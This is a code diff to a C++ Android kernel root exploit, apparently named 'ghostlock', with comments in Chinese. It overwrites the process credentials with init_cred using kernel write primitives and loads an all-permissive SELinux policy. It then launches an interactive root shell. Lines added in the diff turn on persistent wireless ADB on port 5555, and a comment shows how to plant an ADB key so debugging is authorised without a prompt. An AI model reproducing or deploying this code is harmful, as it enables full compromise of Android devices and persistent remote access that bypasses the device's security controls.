@@ -1,11 +1,8 @@
 #include <cerrno>
 #include <cstdio>
-#include <cstdlib>
 #include <cstring>
-#include <csignal>
 #include <sys/mman.h>
 #include <sys/syscall.h>
-#include <sys/types.h>
 #include <unistd.h>
 #include "../const.h"
 #include "../prim/prim.h"
@@ -14,6 +11,7 @@
 #include <sys/prctl.h>
 #include "misc.h"
 #include "../tools.h"
+#include "../prim2/prim2.h"
 void load_policy_then_root() {
     // 加载自定义 policy：不换主线程 cred（换了之后信号 handler 无权建阻塞文件，写原语失效），
     // 所以子进程换成 init_cred 去写 /sys/fs/selinux/load，用共享内存通信。
@@ -133,7 +131,8 @@ void load_policy_then_root() {
 
     // 子进程换回原始cred，防止退出减少init_cred引用计数
     clean_child(child_pid, child_task, sh);
-    // 载入成功后策略已是全类型 permissive ⇒ 换自己 cred 也不会再丢写原语。
+
+    // 载入成功后策略已是全类型 permissive，换自己为 init_cred，Prim不会失效
     print("把本进程 cred 换成 init_cred并修复寄生写");
     write_1_rt(task + OFF_REAL_CRED, init_cred);
     write_1_rt(task + OFF_CRED, init_cred);
@@ -157,8 +156,18 @@ void load_policy_then_root() {
     syscall(SYS_getresuid, &ph1, &ph2, &suid);
     print("修正后，gid = ", getgid()," suid = ", suid);
 
-    print("════════ 交互式 root shell ════════");
-    print("用户的测试版shell");
+    if (!getenv("SKIP_USAGE_FIX")) {
+        usage_fix();
+    }
+
+    //方便无需电脑运行poc（perf事件普通shell不可开）
+    //注意，termux的adb connect可能不触发同意调试弹窗，可使用root shell免弹窗授权：
+    //cat termux/home/.android/adbkey.pub >> /data/misc/adb/adb_keys
+    print("永久开无线调试");
+    system("setprop persist.adb.tcp.port 5555");
+
+    print("root by ghostlock @natsuu233");
+    Prim::getInstance().derive_now();
     char *argv[] = {(char*)"/system/bin/sh", (char*)"-i", nullptr};
     char *envp[] = {
         (char*)"PATH=/system/bin",
@@ -166,5 +175,4 @@ void load_policy_then_root() {
         (char*)"HOME=/", nullptr
     };
     execve("/system/bin/sh", argv, envp);
-    print("══════ 交互式 root shell 结束 ══════");
 }
